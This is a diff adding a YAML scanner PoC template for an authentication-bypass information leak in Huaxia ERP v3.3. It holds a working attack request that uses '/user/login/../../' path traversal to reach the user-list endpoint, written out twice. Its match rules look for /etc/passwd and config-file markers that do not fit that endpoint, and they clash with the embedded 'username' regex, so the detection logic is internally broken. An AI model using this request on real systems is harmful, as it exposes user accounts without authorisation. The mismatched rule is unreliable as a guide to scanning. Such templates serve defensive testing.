@@ -1,0 +1,70 @@
+Id:
+VulnIde: 'vuln-Tss-0221-2'
+Name: '华夏erp v3.3 后台系统敏感信息泄露漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/user/login/../../jshERP-boot/user/getAllList'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】# 华夏erp v3.3 后台系统敏感信息泄露漏洞
+
+  更新时间：2024-02-26
+
+  漏洞编号：
+
+  漏洞说明：华夏erp v3.3 存在后台系统敏感信息泄露漏洞
+
+  漏洞特征：body="华夏ERP"
+
+  验证脚本：HTTP
+
+
+  GET /user/login/../../jshERP-boot/user/getAllList HTTP/1.1
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8
+  Accept-Language: zh-CN,zh;q=0.8,zh-TW;q=0.7,zh-HK;q=0.5,en-US;q=0.3,en;q=0.2
+  Accept-Encoding: gzip, deflate
+  Connection: close
+  Upgrade-Insecure-Requests: 1
+
+  响应代码特征：200
+
+  响应内容特征：^(?=.
+  ?200)(?=.
+  ?username).*?$
+
+  上传文件定位：
+
+  验证文件来源：公众号：渗透安全HackTwo
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-3596）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
